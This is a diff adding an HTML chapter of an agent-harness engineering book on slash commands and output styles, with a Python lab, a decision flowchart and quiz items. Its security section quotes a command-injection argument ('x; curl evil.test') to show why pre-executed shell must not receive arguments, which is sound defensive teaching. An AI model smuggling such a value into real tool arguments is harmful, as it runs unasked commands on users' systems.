@@ -1,0 +1,338 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>2.2 Slash Commands &amp; Output Styles — Agent Harness Engineering</title>
+<meta name="description" content="Chapter 2.2: slash commands as parameterized prompt templates and output styles as system-prompt overlays — anatomy, argument substitution, file inclusion, shell pre-execution and its injection risk — and the real lesson: when a template is enough, and when it must become a skill, subagent, hook or memory.">
+<link rel="stylesheet" href="assets/book.css">
+<script src="assets/book.js" defer></script>
+</head>
+<body>
+<div class="shell">
+
+<aside class="rail">
+  <a class="home" href="index.html"><span class="glyph">hx</span><span>Agent Harness Engineering</span></a>
+  <div class="rail-label">Chapter 2.2</div>
+  <nav id="toc">
+    <a href="#why"><span class="n">01</span><span>Templates with a name</span><i class="lv dot1"></i></a>
+    <a href="#anatomy"><span class="n">02</span><span>Anatomy of a command</span><i class="lv dot2"></i></a>
+    <a href="#styles"><span class="n">03</span><span>Output styles</span><i class="lv dot2"></i></a>
+    <a href="#boundary"><span class="n">04</span><span>The boundary</span><i class="lv dot2"></i></a>
+    <a href="#flow"><span class="n">05</span><span>A decision rule</span><i class="lv dot3"></i></a>
+    <a href="#security"><span class="n">06</span><span>Pre-execution &amp; injection</span><i class="lv dot3"></i></a>
+    <a href="#frontier"><span class="n">07</span><span>Templates as programs</span><i class="lv dot4"></i></a>
+    <a href="#sources"><span class="n">08</span><span>Sources</span><i class="lv dot3"></i></a>
+    <a href="#lab"><span class="n">09</span><span>Lab 2.2: ext/commands.py</span><i class="lv dot2"></i></a>
+    <a href="#gate"><span class="n">10</span><span>Mastery gate</span><i class="lv dot3"></i></a>
+    <a href="#quiz"><span class="n">11</span><span>Check yourself</span><i class="lv dot2"></i></a>
+    <a href="#glossary"><span class="n">12</span><span>Glossary &amp; sources</span><i class="lv dot1"></i></a>
+  </nav>
+  <div class="pn">
+    <a href="2-1-hooks.html"><b>← Previous</b>2.1 Hooks</a>
+    <a href="2-3-skills.html"><b>Next →</b>2.3 Skills</a>
+  </div>
+  <button class="theme-btn" type="button">Theme: auto</button>
+</aside>
+
+<main>
+<header class="chapter measure">
+  <div class="crumbs"><a href="index.html">Book</a> / Part II — The Extension Surface / Phase 5</div>
+  <span class="badge">Chapter 2.2 · Weeks 10–11</span>
+  <h1>Slash commands &amp; output styles</h1>
+  <p class="standfirst">The two simplest extensions a harness offers are a named prompt template the user can invoke, and an overlay that changes how every response looks. They are worth a chapter not because they are hard, but because they are where teams first learn the most important judgment in Part II: knowing when a simple mechanism is enough, and recognizing the moment it stops being enough.</p>
+  <dl class="meta">
+    <div><dt>Phase</dt><dd>P5 · weeks 10–11</dd></div>
+    <div><dt>Lab output</dt><dd><code>ext/commands.py</code> + a migration write-up</dd></div>
+    <div><dt>Builds on</dt><dd>1.3 (assembly), 2.1 (hooks)</dd></div>
+    <div><dt>Reading time</dt><dd>~45 minutes</dd></div>
+  </dl>
+  <div class="ladder" aria-label="How this chapter deepens">
+    <div><b style="color:var(--l1)"><i class="dot1"></i>Foundations</b>A template with a name and arguments.</div>
+    <div><b style="color:var(--l2)"><i class="dot2"></i>Working knowledge</b>Frontmatter, substitution, inclusion, overlays.</div>
+    <div><b style="color:var(--l3)"><i class="dot3"></i>Production depth</b>The decision rule; pre-execution security.</div>
+    <div><b style="color:var(--l4)"><i class="dot4"></i>Research frontier</b>Prompt templates as optimizable programs.</div>
+  </div>
+</header>
+
+<section id="why" class="measure">
+  <h2><span class="hn">01</span>Templates with a name <span class="lvl l1">Foundations</span></h2>
+  <p class="lede">Every team has prompts it types again and again: "review this diff against our style guide," "write a commit message for the staged changes," "explain this stack trace." A <strong>slash command</strong> gives such a prompt a name and parameters, so that <code>/review src/auth.py</code> expands into the full, carefully written instruction, with the right files attached and the right context pre-gathered.</p>
+  <p>If you have used shell aliases, text-expansion snippets, or mail-merge form letters, you already understand the mechanism. What makes commands interesting in a harness is what they can bundle with the text: which tools are allowed while the command runs, which model to use, which files to attach, which shell commands to run first so their output lands in the prompt.</p>
+  <p>An <strong>output style</strong> is the session-wide sibling: instead of expanding one prompt, it overlays the system prompt to change how <em>every</em> response is shaped, whether concise, explanatory, or teaching-oriented, without changing what the agent is able to do.</p>
+</section>
+
+<section id="anatomy" class="measure">
+  <h2><span class="hn">02</span>Anatomy of a command <span class="lvl l2">Working knowledge</span></h2>
+  <p>A command is a Markdown file. Optional frontmatter declares metadata; the body is the template.</p>
+  <div class="file"><span class="path">.claude/commands/review.md → /review</span><span class="tag">template</span></div>
+<pre><code>---
+description: Review a file against the team style guide and report issues by severity
+argument-hint: "&lt;path&gt; [focus]"
+arguments: [path, focus]
+allowed-tools: Read Grep Bash(git diff *)
+model: sonnet
+---
+Review <span class="t-k">$path</span> against our conventions in @docs/style-guide.md.
+Focus especially on: <span class="t-k">$focus</span>
+
+Recent commits on this branch:
+!`git log -5 --oneline`
+
+Report findings grouped as BLOCKER / SHOULD-FIX / NIT, each with file:line.
+Do not edit any files.</code></pre>
+  <p>The pieces, using Claude Code's current syntax as the reference implementation:</p>
+  <div class="tw"><table>
+    <thead><tr><th>Element</th><th>Syntax</th><th>What it does</th></tr></thead>
+    <tbody>
+      <tr><td><b>Name &amp; namespace</b></td><td>file path</td><td><code>commands/review.md</code> → <code>/review</code>; subdirectories become namespaces (<code>commands/frontend/component.md</code> → <code>/frontend:component</code>)</td></tr>
+      <tr><td><b>Description</b></td><td><code>description:</code></td><td>Shown in menus and, if the command may be model-invoked, kept in context so the model knows it exists</td></tr>
+      <tr><td><b>Arguments</b></td><td><code>$ARGUMENTS</code>, <code>$0</code>/<code>$1</code>…, named <code>$path</code></td><td>Substituted from what the user typed; if no placeholder is used, the arguments are appended</td></tr>
+      <tr><td><b>Tool scope</b></td><td><code>allowed-tools:</code></td><td>Pre-approves specific tools while the command runs. Deny and ask rules still win (1.7)</td></tr>
+      <tr><td><b>Model</b></td><td><code>model:</code></td><td>Routes this command to a tier (1.2): a cheap model for commit messages, a strong one for reviews</td></tr>
+      <tr><td><b>File inclusion</b></td><td><code>@path</code></td><td>Attaches a file's contents to the prompt</td></tr>
+      <tr><td><b>Shell pre-execution</b></td><td><code>!`cmd`</code> or a <code>```!</code> block</td><td>Runs before the model sees the prompt; output is inserted as text</td></tr>
+      <tr><td><b>Invocation control</b></td><td><code>disable-model-invocation</code>, <code>user-invocable</code></td><td>Whether only the user, only the model, or both may trigger it</td></tr>
+    </tbody>
+  </table></div>
+  <h3>Namespacing and collisions</h3>
+  <p>Commands come from several scopes: the user's home directory, the project, plugins, and the organization. They can collide. A harness needs explicit resolution rules. Claude Code's are a useful model: enterprise beats personal beats project for same-named items; plugin commands never collide because they are namespaced (<code>/plugin-name:command</code>); and nested project commands are qualified by their path. Whatever rules you choose, make collisions <em>visible</em>. A silently shadowed command is a debugging nightmare and, if a plugin can shadow a trusted command, a security issue.</p>
+</section>
+
+<section id="styles" class="measure">
+  <h2><span class="hn">03</span>Output styles: changing shape, not capability <span class="lvl l2">Working knowledge</span></h2>
+  <p>An output style is a set of instructions sent with every request that changes the agent's tone, role, or response format for a whole session. Claude Code's built-ins illustrate the range: <em>Concise</em> (lead with the result, skip narration), <em>Explanatory</em> (add short "Insight" blocks explaining choices), <em>Learning</em> (explain, and leave small pieces for the human to write), and <em>Proactive</em> (proceed on routine decisions instead of asking).</p>
+  <p>The engineering details are where the lessons are:</p>
+  <ul>
+    <li><strong>Overlay semantics.</strong> A style either <em>adds to</em> or <em>replaces part of</em> the base system prompt. In Claude Code, a custom style drops the built-in software-engineering instructions unless it sets <code>keep-coding-instructions: true</code>. That lets a style turn the harness into a different kind of assistant, such as a writing aid. It also means a careless custom style can silently remove "verify your work" guidance. Make the overlay's semantics explicit and visible.</li>
+    <li><strong>Styles are instructions, not guarantees.</strong> The documentation says so directly, and points to hooks for anything that must happen without fail (Chapter 2.1).</li>
+    <li><strong>Scope.</strong> Styles apply to the main conversation (and forks of it), not to subagents, which have their own system prompts (2.4). A "concise" style does not make your research subagent's summaries concise.</li>
+    <li><strong>Caching.</strong> A style lives in the system prompt, so switching styles mid-session changes the cached prefix. The first request after a switch pays a cache write (Chapter 1.2). Cheap once; expensive if a hook or command flips styles every turn.</li>
+  </ul>
+</section>
+
+<section id="boundary" class="measure">
+  <h2><span class="hn">04</span>The real lesson: when is a template enough? <span class="lvl l2">Working knowledge</span></h2>
+  <p>The curriculum is explicit that the genuinely useful lesson in this chapter is <strong>the boundary</strong>. A template is enough when the task is:</p>
+  <div class="cards">
+    <div class="card"><div class="k">Stateless</div><p>It doesn't need to remember anything between invocations or carry intermediate results.</p></div>
+    <div class="card"><div class="k">Single-shot</div><p>One expansion, then the normal agent loop takes over. No branching procedure baked into the template.</p></div>
+    <div class="card"><div class="k">Fully specified by its arguments</div><p>Everything it needs is in the arguments, a few included files, and a few pre-executed commands.</p></div>
+  </div>
+  <p>It is <em>not</em> enough when the task needs:</p>
+  <ul>
+    <li><strong>Conditional logic</strong>: "if the project uses Poetry do X, if it uses uv do Y, if neither…" Prose if-then trees in prompts are brittle (Chapter 1.3's "wrong altitude") and better expressed as a script.</li>
+    <li><strong>Helper code</strong>: computing a version bump, parsing a changelog, validating a manifest. Deterministic work belongs in scripts the agent runs, not in instructions it interprets.</li>
+    <li><strong>Large reference material</strong>: a 40-step runbook, an API reference, a style guide with examples. Pasting it into every invocation is the context tax at its worst.</li>
+    <li><strong>Its own tool constraints or isolation</strong>: a read-only reviewer, a search over hundreds of files. That calls for a separate context with its own tools, which is a subagent.</li>
+  </ul>
+  <div class="note warn"><span class="h">The common failure: the 3,000-token command</span><p>Teams routinely over-invest in commands. A <code>/release</code> command starts as eight lines. Over months it accretes edge cases, reference tables, and "if this, then that" paragraphs, until every invocation injects 3,000 tokens of which 300 matter, and the model's adherence drops as the prompt gets longer. That command should have become a <strong>skill</strong> (Chapter 2.3), whose short description is always visible, whose body loads only when needed, whose reference material loads only when the body points to it, and whose deterministic steps run as scripts that never enter context at all.</p></div>
+  <h3>Production has already converged</h3>
+  <p>Claude Code has formally merged the two mechanisms: a file at <code>.claude/commands/deploy.md</code> and a skill at <code>.claude/skills/deploy/SKILL.md</code> both create <code>/deploy</code> and behave the same way, and the documentation recommends skills for new work. The difference is now a matter of <em>loading and invocation policy</em> expressed in frontmatter: <code>disable-model-invocation: true</code> makes something user-only, like a classic command, and <code>user-invocable: false</code> makes it model-only. The conceptual boundary in this chapter is unchanged. What changed is that crossing it no longer requires changing file formats.</p>
+</section>
+
+<section id="flow" class="measure">
+  <h2><span class="hn">05</span>A decision rule <span class="lvl l3">Production depth</span></h2>
+  <p>The gate asks you to write the decision rule as a flowchart. Here is a defensible version that covers the neighbors as well, since in practice people reach for a command when they need one of five other things:</p>
+  <figure>
+  <svg viewBox="0 0 720 420" role="img" aria-label="Decision flowchart. First question: must it happen every time, regardless of what the model decides? If yes, use a hook. Otherwise: is it a standing fact about the project? If yes, use CLAUDE.md memory. Otherwise: does it change how every response looks for the session? If yes, use an output style. Otherwise: does it need its own context window, its own tools, or produce lots of intermediate reading? If yes, use a subagent. Otherwise: does it need helper scripts, large reference material, conditional procedure, or should the model invoke it automatically? If yes, use a skill. Otherwise: a slash command.">
+    <defs><marker id="fa2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 1 L9 5 L0 9 z" fill="var(--ink-3)"/></marker></defs>
+    <g font-size="12">
+      <g text-anchor="start">
+        <rect x="20" y="12" width="420" height="44" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/><text x="34" y="31" font-weight="700" fill="var(--ink)">Must it happen every time, whatever the model decides?</text><text x="34" y="47" font-size="10.5" fill="var(--ink-3)">format after edit · block a path · require green tests</text>
+        <rect x="20" y="80" width="420" height="44" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/><text x="34" y="99" font-weight="700" fill="var(--ink)">Is it a standing fact about the project?</text><text x="34" y="115" font-size="10.5" fill="var(--ink-3)">test command · layout · conventions</text>
+        <rect x="20" y="148" width="420" height="44" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/><text x="34" y="167" font-weight="700" fill="var(--ink)">Does it reshape every response this session?</text><text x="34" y="183" font-size="10.5" fill="var(--ink-3)">tone · length · teaching mode</text>
+        <rect x="20" y="216" width="420" height="54" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/><text x="34" y="235" font-weight="700" fill="var(--ink)">Does it need its own context, its own tools,</text><text x="34" y="251" font-weight="700" fill="var(--ink)">or lots of reading the parent doesn't need?</text><text x="34" y="265" font-size="10.5" fill="var(--ink-3)">broad search · independent review · fan-out</text>
+        <rect x="20" y="294" width="420" height="54" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/><text x="34" y="313" font-weight="700" fill="var(--ink)">Helper scripts, big reference, conditional procedure,</text><text x="34" y="329" font-weight="700" fill="var(--ink)">or should the model pick it up automatically?</text><text x="34" y="343" font-size="10.5" fill="var(--ink-3)">release runbook · migration procedure</text>
+      </g>
+      <g font-weight="700" text-anchor="middle">
+        <rect x="540" y="14" width="160" height="40" rx="20" fill="var(--violet-soft)" stroke="var(--violet)"/><text x="620" y="39" fill="var(--violet)">Hook (2.1)</text>
+        <rect x="540" y="82" width="160" height="40" rx="20" fill="var(--teal-soft)" stroke="var(--teal)"/><text x="620" y="107" fill="var(--teal)">CLAUDE.md (1.3)</text>
+        <rect x="540" y="150" width="160" height="40" rx="20" fill="var(--warn-soft)" stroke="var(--warn)"/><text x="620" y="175" fill="var(--warn)">Output style</text>
+        <rect x="540" y="223" width="160" height="40" rx="20" fill="var(--accent-soft)" stroke="var(--accent)"/><text x="620" y="248" fill="var(--accent)">Subagent (2.4)</text>
+        <rect x="540" y="301" width="160" height="40" rx="20" fill="var(--pass-soft)" stroke="var(--pass)"/><text x="620" y="326" fill="var(--pass)">Skill (2.3)</text>
+        <rect x="140" y="372" width="180" height="40" rx="20" fill="var(--surface-2)" stroke="var(--ink-2)"/><text x="230" y="397" fill="var(--ink)">Slash command</text>
+      </g>
+      <g stroke="var(--ink-3)" stroke-width="1.4">
+        <line x1="442" y1="34" x2="537" y2="34" marker-end="url(#fa2)"/><line x1="442" y1="102" x2="537" y2="102" marker-end="url(#fa2)"/><line x1="442" y1="170" x2="537" y2="170" marker-end="url(#fa2)"/><line x1="442" y1="243" x2="537" y2="243" marker-end="url(#fa2)"/><line x1="442" y1="321" x2="537" y2="321" marker-end="url(#fa2)"/>
+        <line x1="230" y1="58" x2="230" y2="77" marker-end="url(#fa2)"/><line x1="230" y1="126" x2="230" y2="145" marker-end="url(#fa2)"/><line x1="230" y1="194" x2="230" y2="213" marker-end="url(#fa2)"/><line x1="230" y1="272" x2="230" y2="291" marker-end="url(#fa2)"/><line x1="230" y1="350" x2="230" y2="369" marker-end="url(#fa2)"/>
+      </g>
+      <g font-size="10.5" fill="var(--ink-3)" font-weight="700"><text x="470" y="29">yes</text><text x="470" y="97">yes</text><text x="470" y="165">yes</text><text x="470" y="238">yes</text><text x="470" y="316">yes</text><text x="238" y="72">no</text><text x="238" y="140">no</text><text x="238" y="208">no</text><text x="238" y="286">no</text><text x="238" y="364">no</text></g>
+    </g>
+  </svg>
+  <figcaption><b>Figure 1.</b> One defensible ordering. Guarantees come first because nothing else provides them. Standing facts and session-wide shape come next because they are cheap and global. Isolation comes before capability depth because a subagent can itself use skills. A slash command is what remains: a stateless, user-invoked, fully specified template. Expect real cases to combine mechanisms, for example a command that delegates to a subagent.</figcaption>
+  </figure>
+</section>
+
+<section id="security" class="measure">
+  <h2><span class="hn">06</span>Pre-execution and injection <span class="lvl l3">Production depth</span></h2>
+  <p>Shell pre-execution (<code>!`git diff --staged`</code>) is the most powerful command feature and the most dangerous. It runs a shell command <em>before</em> the model sees the prompt, which means no model judgment stands between the template and the shell. Three rules:</p>
+  <ol>
+    <li><strong>Pre-execution goes through the policy engine.</strong> Claude Code checks each pre-executed command against permission rules. A deny aborts the invocation, and, outside auto mode, so does any outcome other than allow, because there is no point at which to show a prompt. <code>allowed-tools</code> can pre-approve, but deny and ask still win. Organizations can disable shell pre-execution entirely.</li>
+    <li><strong>Never interpolate arguments into pre-executed shell without quoting.</strong> If a template contains <code>!`git log -- $1`</code> and arguments are substituted <em>before</em> execution, a user, or a model invoking the command, can pass <code>x; curl evil.test</code> as the argument. Either execute pre-commands before argument substitution, or substitute with shell quoting (<code>shlex.quote</code>), or forbid placeholders inside pre-executed commands with a lint. The lab takes the last option.</li>
+    <li><strong>Failure semantics are part of the contract.</strong> If a pre-executed command fails, the template is incomplete. Abort the invocation with a clear message rather than sending the model a prompt with a hole in it. Claude Code aborts on non-zero exit, while treating the conventional exit 1 of search and comparison tools such as <code>grep</code> and <code>diff</code> as a normal result.</li>
+  </ol>
+  <p>Commands arriving through plugins (Chapter 2.7) inherit all of these risks plus a supply-chain one: a template is prompt content written by someone else, injected into your agent's context with the user's authority.</p>
+</section>
+
+<section id="frontier" class="measure">
+  <h2><span class="hn">07</span>Templates as programs <span class="lvl l4">Research frontier</span></h2>
+  <p>A slash command is a small program in a language whose interpreter is a model. The research view treats that literally. DSPy (Chapter 4.4) replaces hand-written prompt templates with <em>declarative signatures</em> (inputs, outputs, a short task description) and compiles them into prompts, optimizing instructions and examples against a metric. TextGrad treats the template's text as a parameter and uses model-written critiques as a gradient. From that vantage point, a team's library of commands is a set of untested, unversioned, unoptimized programs, and Part IV's harness-evolution systems are what happens when you start treating them as optimizable artifacts.</p>
+  <p>A practical consequence today: give commands the same discipline as code. Version them, review diffs to them, and, for the important ones, keep a handful of example invocations with expected outcomes so a template edit can be regression-tested (Chapter 3.6). The course's second law, <em>every change is a hypothesis</em>, applies to a twelve-line Markdown file as much as to the loop.</p>
+</section>
+
+<section id="sources" class="measure">
+  <h2><span class="hn">08</span>Sources <span class="lvl l3">Production depth</span></h2>
+  <p class="sub">The curriculum lists no papers for this chapter. These primary sources describe the mechanisms as shipped.</p>
+  <article class="paper" id="p-cmds">
+    <div class="ph">
+      <div class="kind">Documentation · Claude Code <span class="verified">read 2026-10-15</span></div>
+      <h3>Slash commands and skills (unified)</h3>
+      <div class="by"><a href="https://code.claude.com/docs/en/slash-commands">code.claude.com/docs/en/slash-commands</a> · <a href="https://code.claude.com/docs/en/skills">/skills</a></div>
+    </div>
+    <div class="pb">
+      <p>Read for: the frontmatter fields, including <code>allowed-tools</code>, <code>model</code>, <code>arguments</code>, and the two invocation-control flags; argument substitution rules (<code>$ARGUMENTS</code>, 0-based <code>$N</code>, named arguments, appending when no placeholder is used, escaping literal dollars); the two pre-execution syntaxes and their permission and failure semantics; collision resolution across scopes; and the context-cost rules. Descriptions stay in context, truncated to 1,536 characters in the listing; full bodies load only on invocation; recently invoked bodies are re-attached after compaction within a budget. The headline fact for this chapter is that commands and skills are now one mechanism, with skills recommended for new work.</p>
+    </div>
+  </article>
+  <article class="paper" id="p-styles">
+    <div class="ph">
+      <div class="kind">Documentation · Claude Code <span class="verified">read 2026-10-15</span></div>
+      <h3>Output styles</h3>
+      <div class="by"><a href="https://code.claude.com/docs/en/output-styles">code.claude.com/docs/en/output-styles</a></div>
+    </div>
+    <div class="pb">
+      <p>Read for: the built-in styles; custom style files at user, project, and managed scopes; the <code>keep-coding-instructions</code> flag, which decides whether the base engineering instructions survive the overlay; scope (main conversation and forks, not subagents); and the documentation's own comparison table, which matches each need to the right mechanism. It agrees with this chapter's decision rule: CLAUDE.md for knowledge, styles for shape, skills for task procedures, hooks for guarantees, subagents for isolated helpers.</p>
+    </div>
+  </article>
+  <article class="paper" id="p-bea2">
+    <div class="ph">
+      <div class="kind">Conceptual root</div>
+      <h3>Building Effective Agents — prompt chaining</h3>
+      <div class="by">Anthropic, 2024 · <a href="0-1-what-a-harness-is.html#p-bea">deep dive in Chapter 0.1</a></div>
+    </div>
+    <div class="pb"><p>A command that pre-gathers context with <code>!</code> and then asks for one well-specified output is a one-step <em>prompt chain</em> with a programmatic gate: the pre-execution either succeeds or aborts. When you notice yourself wanting <em>several</em> such steps with checks between them, you are designing a workflow, and a skill with scripts, or an orchestrating command that delegates to subagents, is the better container.</p></div>
+  </article>
+</section>
+
+<section id="lab" class="measure">
+  <h2><span class="hn">09</span>Lab 2.2 — <code>ext/commands.py</code> <span class="lvl l2">Working knowledge</span></h2>
+  <p>Implement frontmatter parsing, <code>$ARGUMENTS</code> and positional substitution, <code>@file</code> inclusion, and <code>!command</code> pre-execution. Author three commands. Then take one that has grown past about 1,500 tokens and refactor it into a skill in Chapter 2.3, documenting what forced the migration.</p>
+<pre class="solo"><code>FRONT = re.compile(<span class="t-s">r"\A---\n(.*?)\n---\n"</span>, re.S)
+PREEXEC = re.compile(<span class="t-s">r"(?m)(^|(?&lt;=\s))!`([^`]+)`"</span>)
+PLACEHOLDER = re.compile(<span class="t-s">r"(?&lt;!\\)\$(ARGUMENTS|\d+|[A-Za-z_]\w*)"</span>)
+INCLUDE = re.compile(<span class="t-s">r"(?&lt;![\w`])@([\w./-]+)"</span>)
+
+<span class="t-k">@dataclass</span>
+<span class="t-k">class</span> Command:
+    name: str; meta: dict; body: str; source: Path
+
+<span class="t-k">def</span> load(root: Path) -&gt; dict[str, Command]:
+    cmds = {}
+    <span class="t-k">for</span> p <span class="t-k">in</span> sorted(root.rglob(<span class="t-s">"*.md"</span>)):
+        text = p.read_text()
+        m = FRONT.match(text)
+        meta, body = (yaml.safe_load(m.group(<span class="t-n">1</span>)) <span class="t-k">or</span> {}, text[m.end():]) <span class="t-k">if</span> m <span class="t-k">else</span> ({}, text)
+        name = <span class="t-s">":"</span>.join(p.relative_to(root).with_suffix(<span class="t-s">""</span>).parts)
+        lint(name, body)                                                  <span class="t-c"># see below</span>
+        cmds[name] = Command(name, meta, body, p)
+    <span class="t-k">return</span> cmds
+
+<span class="t-k">def</span> lint(name: str, body: str) -&gt; <span class="t-k">None</span>:
+    <span class="t-k">for</span> m <span class="t-k">in</span> PREEXEC.finditer(body):
+        <span class="t-k">if</span> PLACEHOLDER.search(m.group(<span class="t-n">2</span>)):                             <span class="t-c"># arguments must never reach the shell</span>
+            <span class="t-k">raise</span> CommandLintError(<span class="t-s">f"/{name}: placeholder inside !`…` pre-execution"</span>)
+    <span class="t-k">if</span> count_tokens(body) &gt; <span class="t-n">1500</span>:
+        warn(<span class="t-s">f"/{name}: body is over 1,500 tokens. Consider migrating to a skill (Chapter 2.3)."</span>)
+
+<span class="t-k">def</span> render(cmd: Command, argstring: str, cwd: Path, policy, scope) -&gt; str:
+    <span class="t-c"># 1) pre-execute on the RAW template (no user input inside), through the policy engine</span>
+    <span class="t-k">def</span> run(m):
+        decision = policy.decide_shell(m.group(<span class="t-n">2</span>), preapproved=cmd.meta.get(<span class="t-s">"allowed-tools"</span>, <span class="t-s">""</span>))
+        <span class="t-k">if</span> decision != <span class="t-s">"allow"</span>:
+            <span class="t-k">raise</span> CommandAborted(<span class="t-s">f"/{cmd.name}: pre-execution of {m.group(2)!r} was {decision}"</span>)
+        out, code = run_sandboxed(m.group(<span class="t-n">2</span>), cwd, timeout=<span class="t-n">30</span>)
+        <span class="t-k">if</span> code <span class="t-k">not in</span> (<span class="t-n">0</span>, <span class="t-n">1</span>):                                         <span class="t-c"># 1 = "no match" for grep/diff</span>
+            <span class="t-k">raise</span> CommandAborted(<span class="t-s">f"/{cmd.name}: {m.group(2)!r} exited {code}"</span>)
+        <span class="t-k">return</span> m.group(<span class="t-n">1</span>) + out.strip()
+    body = PREEXEC.sub(run, cmd.body)
+
+    <span class="t-c"># 2) include files (workspace-scoped, size-capped)</span>
+    body = INCLUDE.sub(<span class="t-k">lambda</span> m: include_file(scope.resolve(m.group(<span class="t-n">1</span>), cwd), max_tokens=<span class="t-n">4000</span>), body)
+
+    <span class="t-c"># 3) substitute arguments last, into text only</span>
+    args, named = shlex.split(argstring), cmd.meta.get(<span class="t-s">"arguments"</span>, [])
+    used = <span class="t-k">False</span>
+    <span class="t-k">def</span> sub(m):
+        <span class="t-k">nonlocal</span> used
+        tok = m.group(<span class="t-n">1</span>)
+        <span class="t-k">if</span> tok == <span class="t-s">"ARGUMENTS"</span>: used = <span class="t-k">True</span>; <span class="t-k">return</span> argstring
+        <span class="t-k">if</span> tok.isdigit():     used = <span class="t-k">True</span>; i = int(tok); <span class="t-k">return</span> args[i] <span class="t-k">if</span> i &lt; len(args) <span class="t-k">else</span> m.group(<span class="t-n">0</span>)
+        <span class="t-k">if</span> tok <span class="t-k">in</span> named:      used = <span class="t-k">True</span>; i = named.index(tok); <span class="t-k">return</span> args[i] <span class="t-k">if</span> i &lt; len(args) <span class="t-k">else</span> <span class="t-s">""</span>
+        <span class="t-k">return</span> m.group(<span class="t-n">0</span>)
+    body = PLACEHOLDER.sub(sub, body).replace(<span class="t-s">"\\$"</span>, <span class="t-s">"$"</span>)
+    <span class="t-k">if not</span> used <span class="t-k">and</span> argstring:
+        body += <span class="t-s">f"\n\nARGUMENTS: {argstring}"</span>
+    <span class="t-k">return</span> body</code></pre>
+  <p>The ordering is the security design: pre-execution sees only author-written text, file inclusion goes through the workspace scope from Chapter 1.6, and user-supplied arguments land only in text the model reads. The model may still be manipulated by an argument (that is Chapter 3.7's problem), but the argument can never become a shell command by itself.</p>
+  <h3>Three commands to author</h3>
+  <ul>
+    <li><code>/commit</code>: pre-executes <code>git diff --staged</code>, writes a conventional commit message, routed to a small model.</li>
+    <li><code>/review &lt;path&gt;</code>: includes the style guide, pre-executes recent history, read-only tools.</li>
+    <li><code>/release &lt;version&gt;</code>: deliberately grow this one until it exceeds 1,500 tokens (changelog rules, version files, tagging conventions, edge cases), then write half a page on what forced migrating it to a skill: length, conditional logic, deterministic steps, reference material. That write-up is the Chapter 2.3 lab's starting point.</li>
+  </ul>
+</section>
+
+<section id="gate" class="measure">
+  <h2><span class="hn">10</span>Mastery gate <span class="lvl l3">Production depth</span></h2>
+  <div class="gate">
+    <span class="h">Gate 2.2 — the decision rule, applied cold</span>
+    <p>Write the decision rule (command vs. skill vs. subagent, plus the neighbors) as a flowchart, and apply it correctly to ten scenarios given to you cold.</p>
+  </div>
+  <p>Practice set. Decide, then open each to compare:</p>
+  <details class="q"><summary>1 · "Write a conventional commit message for the staged diff."</summary><div class="a"><p><strong>Slash command.</strong> Stateless, single-shot, fully specified by the staged diff (pre-executed). Route to a small model.</p></div></details>
+  <details class="q"><summary>2 · "Run our release: bump versions in five files, regenerate the changelog, tag, and verify."</summary><div class="a"><p><strong>Skill.</strong> A procedure with deterministic steps (scripts), reference conventions, and branching. Model-invocable when the user says "cut a release."</p></div></details>
+  <details class="q"><summary>3 · "Find every use of the deprecated <code>old_auth()</code> API across the monorepo and report them."</summary><div class="a"><p><strong>Subagent.</strong> Read-heavy fan-out whose intermediate reading the parent doesn't need. Return a structured list. A cheap model is fine.</p></div></details>
+  <details class="q"><summary>4 · "Always run prettier on files Claude edits."</summary><div class="a"><p><strong>Hook</strong> (PostToolUse). It must happen every time.</p></div></details>
+  <details class="q"><summary>5 · "This repo uses pnpm, never npm."</summary><div class="a"><p><strong>CLAUDE.md</strong> for the fact, and if it must be enforced, also a <strong>PreToolUse hook or deny rule</strong> on <code>npm install</code>.</p></div></details>
+  <details class="q"><summary>6 · "For this session, answer in terse bullet points."</summary><div class="a"><p><strong>Output style</strong> (or just say it in the conversation if it is truly one-off).</p></div></details>
+  <details class="q"><summary>7 · "Generate a PR description from the branch diff using our template."</summary><div class="a"><p><strong>Slash command.</strong> A template plus pre-executed <code>git diff main...HEAD</code>. If the template grows sections with conditional rules per PR type, revisit.</p></div></details>
+  <details class="q"><summary>8 · "Perform a database migration following our 40-step runbook with reference SQL snippets."</summary><div class="a"><p><strong>Skill.</strong> Large reference loaded progressively, with scripts for the deterministic checks. Pair it with hooks or policy that gate destructive SQL.</p></div></details>
+  <details class="q"><summary>9 · "Get an independent review of the diff without the author's reasoning influencing it."</summary><div class="a"><p><strong>Subagent</strong> with read-only tools and a context containing only the diff and the criteria. Isolation is the point (Chapter 3.5's evaluator).</p></div></details>
+  <details class="q"><summary>10 · "Never let the agent commit files named <code>.env</code>."</summary><div class="a"><p><strong>Hook or policy rule.</strong> A guarantee, not an instruction. Also a <code>.gitignore</code> entry, and a CLAUDE.md note explaining why so the model plans around it.</p></div></details>
+</section>
+
+<section id="quiz" class="measure">
+  <h2><span class="hn">11</span>Check yourself <span class="lvl l2">Working knowledge</span></h2>
+  <details class="q"><summary>What three properties make a task a good fit for a slash command?</summary><div class="a"><p>It is stateless, single-shot, and fully specified by its arguments (plus a few included files and pre-executed commands).</p></div></details>
+  <details class="q"><summary>Why should pre-execution happen before argument substitution?</summary><div class="a"><p>So that user- or model-supplied arguments can never become part of a shell command. Pre-executed commands contain only author-written text; arguments are substituted afterward, into text the model reads.</p></div></details>
+  <details class="q"><summary>A custom output style made your agent stop running tests before finishing. What likely happened?</summary><div class="a"><p>The style replaced the base engineering instructions, which in Claude Code happens unless <code>keep-coding-instructions: true</code>, and those included verification guidance. Restore them, and move "run tests before finishing" into a Stop hook so it no longer depends on prompt text.</p></div></details>
+  <details class="q"><summary>Why did Claude Code merge commands into skills, and what did it keep distinct?</summary><div class="a"><p>A command is a special case of a skill: a skill without supporting files, invoked by the user. Merging removes a format boundary that forced rewrites when commands grew. The distinction that remains is invocation policy, user-only versus model-invocable, expressed as frontmatter flags.</p></div></details>
+  <details class="q"><summary>What does switching output styles mid-session cost, and why?</summary><div class="a"><p>A cache write on the next request. The style lives in the system prompt, part of the cached prefix, so changing it invalidates the prefix from that point (Chapter 1.2).</p></div></details>
+</section>
+
+<section id="glossary" class="measure">
